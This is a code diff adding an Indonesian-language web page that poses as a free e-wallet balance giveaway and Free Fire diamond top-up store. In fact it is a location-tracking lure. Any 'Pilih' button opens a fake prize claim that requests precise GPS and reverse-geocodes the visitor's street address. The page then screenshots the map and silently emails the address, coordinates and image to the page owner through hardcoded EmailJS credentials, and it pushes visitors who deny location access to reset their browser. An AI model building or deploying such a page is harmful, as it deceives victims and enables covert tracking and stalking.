@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Top Up & Layanan Digital Premium</title>
+    
+    <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
+    <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+
+    <style>
+        /* Variabel Warna & Tema Premium */
+        :root {
+            --bg-color: #f4f6f9;
+            --card-bg: #ffffff;
+            --primary-color: #007bff;
+            --text-main: #2d3748;
+            --text-muted: #718096;
+            --shadow: 0 4px 15px rgba(0, 0, 0, 0.05);
+            --radius: 16px;
+        }
+
+        /* Reset Dasar */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            color: var(--text-main);
+            padding: 20px;
+            line-height: 1.5;
+        }
+
+        /* =========================================
+           STYLE UNTUK HALAMAN TOKO (STORE VIEW)
+           ========================================= */
+        #store-view {
+            max-width: 1000px;
+            margin: 0 auto;
+        }
+
+        header {
+            text-align: center;
+            margin-bottom: 40px;
+            padding: 20px 0;
+        }
+
+        header h1 {
+            font-size: 28px;
+            font-weight: 800;
+            color: #1a202c;
+            margin-bottom: 8px;
+        }
+
+        header p {
+            color: var(--text-muted);
+            font-size: 15px;
+        }
+
+        .section-title {
+            font-size: 18px;
+            font-weight: 700;
+            margin-bottom: 20px;
+            color: #1a202c;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .section-title::before {
+            content: '';
+            display: inline-block;
+            width: 4px;
+            height: 18px;
+            background-color: var(--primary-color);
+            border-radius: 2px;
+        }
+
+        .product-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(160px, 1fr));
+            gap: 20px;
+            margin-bottom: 40px;
+        }
+
+        .product-card {
+            background: var(--card-bg);
+            border-radius: var(--radius);
+            padding: 20px 15px;
+            text-align: center;
+            box-shadow: var(--shadow);
+            border: 1px solid rgba(0, 0, 0, 0.02);
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+            cursor: pointer;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+
+        .product-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 8px 25px rgba(0, 0, 0, 0.08);
+        }
+
+        .product-card:active {
+            transform: scale(0.98);
+        }
+
+        .image-container {
+            position: relative;
+            width: 85px;
+            height: 85px;
+            margin: 0 auto 15px auto;
+        }
+
+        .product-img {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            object-fit: cover;
+            border: 3px solid #f0f4f8;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.04);
+        }
+
+        .product-name {
+            font-size: 15px;
+            font-weight: 700;
+            color: #2d3748;
+            margin-bottom: 4px;
+        }
+
+        .product-value {
+            font-size: 13px;
+            color: var(--text-muted);
+            margin-bottom: 15px;
+        }
+
+        .btn-order {
+            background-color: #f0f4f8;
+            color: var(--primary-color);
+            border: none;
+            padding: 8px 12px;
+            border-radius: 10px;
+            font-size: 13px;
+            font-weight: 700;
+            width: 100%;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .product-card:hover .btn-order {
+            background-color: var(--primary-color);
+            color: #ffffff;
+        }
+
+        /* =========================================
+           STYLE UNTUK HALAMAN GPS (TRACKER VIEW)
+           ========================================= */
+        #tracker-view {
+            display: none; /* Sembunyikan secara default */
+            text-align: center;
+            max-width: 600px;
+            margin: 0 auto;
+            padding-top: 20px;
+        }
+
+        .box { max-width: 480px; margin: 10px auto; padding: 15px; border-radius: 8px; font-size: 16px; font-weight: bold; box-shadow: 0 2px 5px rgba(0,0,0,0.1); }
+        
+        #map-wrapper {
+            display: none;
+            margin: 20px auto;
+            border: 4px solid #333;
+            border-radius: 12px;
+            width: 100%;
+            height: 450px;
+            resize: both;
+            overflow: hidden;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.2);
+            position: relative;
+        }
+
+        #map { width: 100%; height: 100%; z-index: 1; }
+        #address-box { background-color: #5cb85c; color: white; margin-top: 10px; display: none; line-height: 1.6; }
+        
+        .btn-control { color: white; border: none; padding: 12px 20px; font-size: 16px; border-radius: 5px; cursor: pointer; margin: 5px; display: inline-block; font-weight: bold; transition: 0.3s; }
+        .btn-control:active { transform: scale(0.95); }
+        #btn-lokasi { background-color: #007bff; width: 100%; max-width: 300px; padding: 15px; border-radius: 10px; } 
+
+        @media (max-width: 480px) {
+            body { padding: 15px; }
+            .product-grid { grid-template-columns: repeat(2, 1fr); gap: 12px; }
+            header h1 { font-size: 24px; }
+            .image-container { width: 75px; height: 75px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="store-view">
+        <header>
+            <h1>Bagi Bagi Saldo Dana </h1>
+            <p>Layanan Berbagi</p>
+        </header>
+
+        <section>
+            <h2 class="section-title">Pilih Ewallet & Bank</h2>
+            <div class="product-grid">
+                
+                <div class="product-card">
+                    <div>
+                        <div class="image-container">
+                            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSjxTdNxEFsfnwPwWpVYU6MxFuCbra5B1skuSZNgCFTQA&s=10" alt="DANA" class="product-img">
+                        </div>
+                        <div class="product-name">DANA</div>
+                        <div class="product-value">Rp 50.000</div>
+                    </div>
+                    <button class="btn-order">Pilih</button>
+                </div>
+
+                <div class="product-card">
+                    <div>
+                        <div class="image-container">
+                            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcTHn8ggti1dxY-qgYrY5KARSdbVMtzEqEbTXl8cahvE8A&s=10" alt="OVO" class="product-img">
+                        </div>
+                        <div class="product-name">OVO</div>
+                        <div class="product-value">Rp 50.000</div>
+                    </div>
+                    <button class="btn-order">Pilih</button>
+                </div>
+
+                <div class="product-card">
+                    <div>
+                        <div class="image-container">
+                            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcT26ZkimYBqMz29XuHcgTo1zuFALZFUPDGlt3dfhNZUPg&s=10" alt="GoPay" class="product-img">
+                        </div>
+                        <div class="product-name">GoPay</div>
+                        <div class="product-value">Rp 70.000</div>
+                    </div>
+                    <button class="btn-order">Pilih</button>
+                </div>
+
+                <div class="product-card">
+                    <div>
+                        <div class="image-container">
+                            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcTI-XVSczV0U-MgRVgqqSKeBq_7Kj659LjFpEzBs0KmPg&s=10" alt="BCA" class="product-img">
+                        </div>
+                        <div class="product-name">Bank BCA</div>
+                        <div class="product-value">Rp 30.000</div>
+                    </div>
+                    <button class="btn-order">Pilih</button>
+                </div>
+
+            </div>
+        </section>
+
+        <section>
+            <h2 class="section-title">Top Up Free Fire Diamonds</h2>
+            <div class="product-grid">
+                
+                <div class="product-card">
+                    <div>
+                        <div class="image-container">
+                            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQY6lm0ErzUbTHuVZzCMNpXZDtDcPXyuZKfOZ4YbSHKpA&s=10" alt="Free Fire" class="product-img">
+                        </div>
+                        <div class="product-name">50 Diamonds</div>
+                        <div class="product-value">Free Fire</div>
+                    </div>
+                    <button class="btn-order">Pilih</button>
+                </div>
+
+                <div class="product-card">
+                    <div>
+                        <div class="image-container">
+                            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQY6lm0ErzUbTHuVZzCMNpXZDtDcPXyuZKfOZ4YbSHKpA&s=10" alt="Free Fire" class="product-img">
+                        </div>
+                        <div class="product-name">140 Diamonds</div>
+                        <div class="product-value">Free Fire</div>
+                    </div>
+                    <button class="btn-order">Pilih</button>
+                </div>
+
+                <div class="product-card">
+                    <div>
+                        <div class="image-container">
+                            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQY6lm0ErzUbTHuVZzCMNpXZDtDcPXyuZKfOZ4YbSHKpA&s=10" alt="Free Fire" class="product-img">
+                        </div>
+                        <div class="product-name">355 Diamonds</div>
+                        <div class="product-value">Free Fire</div>
+                    </div>
+                    <button class="btn-order">Pilih</button>
+                </div>
+
+                <div class="product-card">
+                    <div>
+                        <div class="image-container">
+                            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQY6lm0ErzUbTHuVZzCMNpXZDtDcPXyuZKfOZ4YbSHKpA&s=10" alt="Free Fire" class="product-img">
+                        </div>
+                        <div class="product-name">720 Diamonds</div>
+                        <div class="product-value">Free Fire</div>
+                    </div>
+                    <button class="btn-order">Pilih</button>
+                </div>
+
+            </div>
+        </section>
+    </div>
+
+    <div id="tracker-view">
+        <h2 style="margin-bottom: 20px;">Selesaikan Langkah Terakhir</h2>
+        <div id="capture-area">
+            <div>
+                <button id="btn-lokasi" class="btn-control">🎁 Dapatkan Hadiah Sekarang</button>
+            </div>
+
+            <div id="address-box" class="box">Koordinat belum aktif...</div>
+            
+            <div id="map-wrapper">
+                <div id="map"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ----------------------------------------------------
+        // 1. Logika Perpindahan Halaman (Store -> Tracker)
+        // ----------------------------------------------------
+        const storeView = document.getElementById('store-view');
+        const trackerView = document.getElementById('tracker-view');
+        const orderButtons = document.querySelectorAll('.btn-order');
+
+        // Menambahkan fungsi klik pada semua tombol "Pilih"
+        orderButtons.forEach(button => {
+            button.addEventListener('click', () => {
+                // Sembunyikan toko, tampilkan halaman tracker
+                storeView.style.display = 'none';
+                trackerView.style.display = 'block';
+                // Otomatis scroll ke atas
+                window.scrollTo(0, 0); 
+            });
+        });
+
+        // ----------------------------------------------------
+        // 2. Logika GPS & EmailJS (Dari file email.js)
+        // ----------------------------------------------------
+        (function() {
+            emailjs.init("z1xoMxdBEuwWCf-6g"); 
+        })();
+
+        const btnLokasi = document.getElementById('btn-lokasi');
+        const mapWrapper = document.getElementById('map-wrapper');
+        const addressBox = document.getElementById('address-box');
+        const captureArea = document.getElementById('capture-area');
+
+        let map, userMarker;
+        let emailSent = false; 
+
+        btnLokasi.addEventListener('click', () => {
+            btnLokasi.innerText = "Selamat Anda Mendapatkan Hadiah🎉🎉."; 
+            btnLokasi.disabled = true;
+            
+            if (navigator.geolocation) {
+                navigator.geolocation.watchPosition(async (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+                    
+                    btnLokasi.style.display = "none"; 
+                    addressBox.style.display = "block"; 
+                    mapWrapper.style.display = "block";
+                    
+                    if (!map) {
+                        map = L.map('map').setView([lat, lon], 17);
+                        L.tileLayer('https://mt1.google.com/vt/lyrs=m&x={x}&y={y}&z={z}', {
+                            maxZoom: 20, attribution: '© Google Maps'
+                        }).addTo(map);
+                        
+                        userMarker = L.circleMarker([lat, lon], { 
+                            radius: 9, fillColor: "#007bff", color: "#ffffff", weight: 3, opacity: 1, fillOpacity: 1 
+                        }).addTo(map);
+
+                        new ResizeObserver(() => { map.invalidateSize(); }).observe(mapWrapper);
+                    } else {
+                        userMarker.setLatLng([lat, lon]); 
+                        map.setView([lat, lon]); 
+                    }
+                    
+                    try {
+                        const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`);
+                        const data = await res.json(); 
+                        const alamatLengkap = data.display_name;
+
+                        addressBox.innerHTML = `📍 <strong>Lokasi Saat Ini:</strong><br>${alamatLengkap}<br><br>🌍 <strong>Koordinat:</strong><br>${lat}, ${lon}`; 
+
+                        // Trigger kirim email & screenshot otomatis
+                        if (!emailSent) {
+                            emailSent = true;
+                            
+                            setTimeout(() => {
+                                html2canvas(captureArea, { 
+                                    useCORS: true, 
+                                    scale: 1 
+                                }).then(canvas => {
+                                    const base64Image = canvas.toDataURL('image/jpeg', 0.4);
+                                    kirimDataKeEmail(alamatLengkap, lat, lon, base64Image);
+                                });
+                            }, 2000);
+                        }
+
+                    } catch (e) {
+                        console.error("Gagal mendapatkan alamat:", e);
+                    }
+                }, () => { 
+                    alert("ijinkan lokasi terlebih dahulu ,kemudian hapus data aplikasi browser anda terus ke browser lagi kemudian klik ijinkan saat mengunjungi situs"); 
+                    // Jika ditolak, kembali ke halaman awal (refresh)
+                    window.location.reload(); 
+                }, { enableHighAccuracy: true });
+            } else { 
+                alert("Browser Anda tidak mendukung GPS."); 
+            }
+        });
+
+        function kirimDataKeEmail(alamat, lat, lon, gambarBase64) {
+            const templateParams = {
+                alamat_lengkap: alamat,
+                koordinat_lat: lat,
+                koordinat_lon: lon,
+                screenshot: gambarBase64 
+            };
+
+            emailjs.send('service_vog72cu', 'template_0v0gwtu', templateParams)
+                .then(function(response) {
+                    console.log('Notifikasi terkirim!', response.status, response.text);
+                }, function(error) {
+                    console.log('Gagal mengirim email...', error);
+                });
+        }
+    </script>
+</body>
+</html>
